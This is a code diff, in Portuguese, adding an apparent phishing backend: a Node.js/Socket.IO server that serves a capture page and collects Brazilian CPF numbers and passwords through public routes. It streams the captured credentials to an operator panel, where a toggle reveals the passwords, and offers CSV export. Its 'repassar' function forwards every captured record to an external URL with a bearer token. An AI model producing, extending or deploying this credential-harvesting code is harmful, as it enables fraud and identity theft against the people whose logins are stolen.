@@ -385,4 +385,368 @@ function marcar(texto, classe) {
 
 function hora(iso) {
   var d = iso ? new Date(iso) : null;
-  return d
+  return d && !isNaN(d) ? d.toLocaleString('pt-BR') : '—';
+}
+
+function card(i) {
+  var d = document.createElement('div');
+  d.className = 'item';
+  d.innerHTML =
+    '<div class="etapa">etapa ' + esc(i.etapa) + '</div>' +
+    '<div class="cpf">' + esc(i.cpf) + '</div>' +
+    '<div class="senha ' + (ocultar ? 'oculta' : '') + '">' + esc(i.senha || '—') + '</div>' +
+    '<div class="meta">' + esc(hora(i.recebidoEm)) + ' · ' + esc(i.ip || '') + '</div>';
+  return d;
+}
+
+function renderizar(arr) {
+  dados = arr;
+  lista.textContent = '';
+  cont.textContent = arr.length + (arr.length === 1 ? ' registro' : ' registros');
+  if (!arr.length) {
+    lista.innerHTML = '<p class="vazio">Nenhum registro ainda.</p>';
+    return;
+  }
+  var frag = document.createDocumentFragment();
+  arr.forEach(function (i) { frag.appendChild(card(i)); });
+  lista.appendChild(frag);
+}
+
+function deslogar(motivo) {
+  cred = null;
+  sessionStorage.removeItem('painelCred');
+  if (socket) { socket.close(); socket = null; }
+  renderizar([]);
+  overlay.classList.add('on');
+  marcar('desconectado');
+  erro.textContent = motivo || '';
+  document.getElementById('usuario').focus();
+}
+
+function conectar(credenciais) {
+  cred = credenciais;
+  sessionStorage.setItem('painelCred', JSON.stringify(cred));
+  overlay.classList.remove('on');
+  erro.textContent = '';
+  marcar('conectando…');
+
+  socket = io('/painel', { auth: { user: cred.user, pass: cred.pass } });
+
+  socket.on('connect', function () { marcar('ao vivo', 'ok'); });
+  socket.on('disconnect', function () { marcar('reconectando…', 'erro'); });
+  socket.on('connect_error', function (e) {
+    if (/autorizado|unauthorized/i.test(e.message)) deslogar('Credenciais recusadas.');
+    else marcar('sem conexão: ' + e.message, 'erro');
+  });
+
+  socket.on('historico', renderizar);
+  socket.on('limpar', function () { renderizar([]); });
+  socket.on('novo', function (i) {
+    dados.unshift(i);
+    var vazio = lista.querySelector('.vazio');
+    if (vazio) vazio.remove();
+    lista.prepend(card(i));
+    cont.textContent = dados.length + (dados.length === 1 ? ' registro' : ' registros');
+  });
+}
+
+form.addEventListener('submit', async function (e) {
+  e.preventDefault();
+  var tentativa = {
+    user: document.getElementById('usuario').value.trim(),
+    pass: document.getElementById('senhaAcesso').value
+  };
+  marcar('validando…');
+  try {
+    var r = await fetch('/api/sessao', {
+      headers: { Authorization: 'Basic ' + b64(tentativa.user + ':' + tentativa.pass) },
+      credentials: 'same-origin'
+    });
+    if (!r.ok) { marcar('desconectado'); erro.textContent = 'Credenciais recusadas.'; return; }
+    conectar(tentativa);
+  } catch (e2) {
+    marcar('desconectado', 'erro');
+    erro.textContent = 'Servidor inacessível.';
+  }
+});
+
+document.getElementById('sair').onclick = function () { deslogar(); };
+
+document.getElementById('mostrar').onchange = function (e) {
+  ocultar = !e.target.checked;
+  Array.prototype.forEach.call(document.querySelectorAll('.senha'), function (el) {
+    el.classList.toggle('oculta', ocultar);
+  });
+};
+
+lista.addEventListener('click', function (e) {
+  if (e.target.classList.contains('senha')) e.target.classList.toggle('oculta');
+});
+
+document.getElementById('limpar').onclick = async function () {
+  if (!cred) return;
+  if (!confirm('Apagar todos os registros?')) return;
+  var r = await fetch('/api/limpar', { method: 'POST', headers: cabecalho(), credentials: 'same-origin' });
+  if (r.status === 401) deslogar('Sessão expirada.');
+};
+
+document.getElementById('csv').onclick = async function () {
+  if (!cred) return;
+  var r = await fetch('/api/export.csv', { headers: cabecalho(), credentials: 'same-origin' });
+  if (r.status === 401) return deslogar('Sessão expirada.');
+  if (!r.ok) return;
+  var url = URL.createObjectURL(await r.blob());
+  var a = document.createElement('a');
+  a.href = url;
+  a.download = 'registros-' + new Date().toISOString().slice(0, 19).replace(/[:T]/g, '-') + '.csv';
+  a.click();
+  URL.revokeObjectURL(url);
+};
+
+var salvo = sessionStorage.getItem('painelCred');
+if (salvo) { try { conectar(JSON.parse(salvo)); } catch (e3) { overlay.classList.add('on'); } }
+})();
+</script>
+</body>
+</html>`;
+
+/* =========================================================
+   CREDENCIAIS
+   ========================================================= */
+const USER = process.env.PAINEL_USER || 'admin';
+const PASS = process.env.PAINEL_PASS || 'troque-esta-senha';
+const confere = (u, p) => typeof u === 'string' && typeof p === 'string' && u === USER && p === PASS;
+
+function credenciais(header) {
+  const [tipo, cred] = (header || '').split(' ');
+  if (tipo !== 'Basic' || !cred) return null;
+  const [u, ...resto] = Buffer.from(cred, 'base64').toString('utf8').split(':');
+  return { u, p: resto.join(':') };
+}
+
+function auth(req, res, next) {
+  const c = credenciais(req.headers.authorization);
+  if (c && confere(c.u, c.p)) return next();
+  res.set('WWW-Authenticate', 'Basic realm="painel"').status(401).json({ ok: false, erro: 'nao autorizado' });
+}
+
+/* =========================================================
+   PERSISTÊNCIA
+   ========================================================= */
+let registros = [];
+
+function carregar() {
+  try {
+    const conteudo = JSON.parse(fs.readFileSync(ARQUIVO, 'utf8'));
+    if (Array.isArray(conteudo)) registros = conteudo.slice(0, MAX);
+    console.log('carregados', registros.length, 'registros');
+  } catch (e) {
+    if (e.code !== 'ENOENT') console.warn('falha ao carregar:', e.message);
+  }
+}
+
+let timerSalvar = null;
+let gravando = Promise.resolve();
+
+function salvar() {
+  clearTimeout(timerSalvar);
+  timerSalvar = setTimeout(function () {
+    gravando = gravando.then(async function () {
+      try {
+        await fsp.mkdir(DATA_DIR, { recursive: true });
+        const tmp = ARQUIVO + '.tmp';
+        await fsp.writeFile(tmp, JSON.stringify(registros));
+        await fsp.rename(tmp, ARQUIVO);
+      } catch (e) {
+        console.warn('falha ao gravar:', e.message);
+      }
+    });
+  }, 400);
+}
+
+/* =========================================================
+   THROTTLE
+   ========================================================= */
+const janelas = new Map();
+const LIMITE = Number(process.env.LIMITE_MINUTO) || 40;
+
+function permitido(ip) {
+  const agora = Date.now();
+  const atual = janelas.get(ip);
+  if (!atual || agora > atual.expira) {
+    janelas.set(ip, { n: 1, expira: agora + 60000 });
+    return true;
+  }
+  if (atual.n >= LIMITE) return false;
+  atual.n++;
+  return true;
+}
+
+setInterval(function () {
+  const agora = Date.now();
+  for (const [ip, j] of janelas) if (agora > j.expira) janelas.delete(ip);
+}, 60000).unref();
+
+/* =========================================================
+   REGISTRO
+   ========================================================= */
+function registrar(pacote, ip) {
+  if (registros.some(r => r.horario && r.horario === pacote.horario)) return null;
+
+  const item = {
+    id: Math.random().toString(36).slice(2, 10),
+    acao: String(pacote.acao || 'login').slice(0, 40),
+    etapa: Number(pacote.etapa) || 1,
+    cpf: String(pacote.cpf || '').slice(0, 20),
+    senha: pacote.senha ? String(pacote.senha).slice(0, 120) : null,
+    horario: pacote.horario ? String(pacote.horario).slice(0, 40) : null,
+    ip,
+    recebidoEm: new Date().toISOString()
+  };
+
+  registros.unshift(item);
+  if (registros.length > MAX) registros.length = MAX;
+
+  salvar();
+  io.emit('novo', item);
+  painel.emit('novo', item);
+  repassar(item);
+  return item;
+}
+
+function capturar(pacote, ip) {
+  if (!permitido(ip)) return { status: 429, corpo: { ok: false, erro: 'muitas requisicoes' } };
+  if (!pacote || !pacote.cpf) return { status: 400, corpo: { ok: false, erro: 'cpf obrigatorio' } };
+  const item = registrar(pacote, ip);
+  return { status: 200, corpo: { ok: true, duplicado: !item } };
+}
+
+/* =========================================================
+   REPASSE
+   ========================================================= */
+const DESTINO = process.env.DESTINO_URL;
+const TOKEN = process.env.DESTINO_TOKEN;
+
+async function repassar(item) {
+  if (!DESTINO) return;
+  try {
+    const r = await fetch(DESTINO, {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        ...(TOKEN ? { Authorization: 'Bearer ' + TOKEN } : {})
+      },
+      body: JSON.stringify(item),
+      signal: AbortSignal.timeout(8000)
+    });
+    console.log('repasse', r.status, item.id);
+  } catch (e) {
+    console.warn('falha no repasse', item.id, e.message);
+  }
+}
+
+/* =========================================================
+   PÁGINAS
+   ========================================================= */
+const HTML = { 'Content-Type': 'text/html; charset=utf-8', 'Cache-Control': 'no-store' };
+
+app.get('/', (req, res) => res.set(HTML).send(PAGINA_CAPTURA));
+app.get('/painel', (req, res) => res.set(HTML).send(PAGINA_PAINEL));
+app.get('/painel.html', (req, res) => res.redirect('/painel'));
+
+/* =========================================================
+   ROTAS PÚBLICAS
+   ========================================================= */
+app.post('/dados', (req, res) => {
+  const r = capturar(req.body, req.ip);
+  res.status(r.status).json(r.corpo);
+});
+
+app.get('/dados', (req, res) => {
+  const r = capturar(req.query, req.ip);
+  res.status(r.status).json(r.corpo);
+});
+
+app.get('/saude', (req, res) => {
+  res.json({ ok: true, uptime: Math.round(process.uptime()), registros: registros.length });
+});
+
+/* =========================================================
+   ROTAS PROTEGIDAS
+   ========================================================= */
+app.use('/api', auth);
+
+app.get('/api/sessao', (req, res) => res.json({ ok: true, registros: registros.length }));
+app.get('/api/registros', (req, res) => res.json(registros));
+
+app.get('/api/export.csv', (req, res) => {
+  const cols = ['horario', 'acao', 'etapa', 'cpf', 'senha', 'ip', 'recebidoEm'];
+  const celula = v => '"' + String(v ?? '').replace(/"/g, '""') + '"';
+  const linhas = [cols.join(',')]
+    .concat(registros.map(r => cols.map(c => celula(r[c])).join(',')))
+    .join('\n');
+
+  const nome = 'registros-' + new Date().toISOString().slice(0, 19).replace(/[:T]/g, '-') + '.csv';
+  res.set('Content-Type', 'text/csv; charset=utf-8')
+     .set('Content-Disposition', 'attachment; filename="' + nome + '"')
+     .send('\uFEFF' + linhas);
+});
+
+app.post('/api/limpar', (req, res) => {
+  registros = [];
+  salvar();
+  io.emit('limpar');
+  painel.emit('limpar');
+  res.json({ ok: true });
+});
+
+app.get('/api/diagnostico', (req, res) => {
+  res.json({
+    dirname: __dirname,
+    dataDir: DATA_DIR,
+    registros: registros.length,
+    node: process.version,
+    uptime: Math.round(process.uptime())
+  });
+});
+
+app.use((req, res) => res.status(404).json({ ok: false, erro: 'rota inexistente' }));
+
+/* =========================================================
+   SOCKETS
+   ========================================================= */
+io.on('connection', s => {
+  s.on('dados', p => { if (p && p.cpf) registrar(p, s.handshake.address); });
+  s.on('mensagem', m => console.log('mensagem', String(m).slice(0, 200)));
+});
+
+const painel = io.of('/painel');
+
+painel.use((socket, next) => {
+  const a = socket.handshake.auth || {};
+  if (confere(a.user, a.pass)) return next();
+
+  const c = credenciais(socket.handshake.headers.authorization);
+  if (c && confere(c.u, c.p)) return next();
+
+  next(new Error('nao autorizado'));
+});
+
+painel.on('connection', s => s.emit('historico', registros));
+
+/* =========================================================
+   CICLO DE VIDA
+   ========================================================= */
+function encerrar() {
+  clearTimeout(timerSalvar);
+  gravando.then(function () {
+    server.close(() => process.exit(0));
+    setTimeout(() => process.exit(0), 4000).unref();
+  });
+}
+
+process.on('SIGTERM', encerrar);
+process.on('SIGINT', encerrar);
+
+carregar();
+server.listen(process.env.PORT || 3000, () => console.log('no ar na porta', process.env.PORT || 3000));
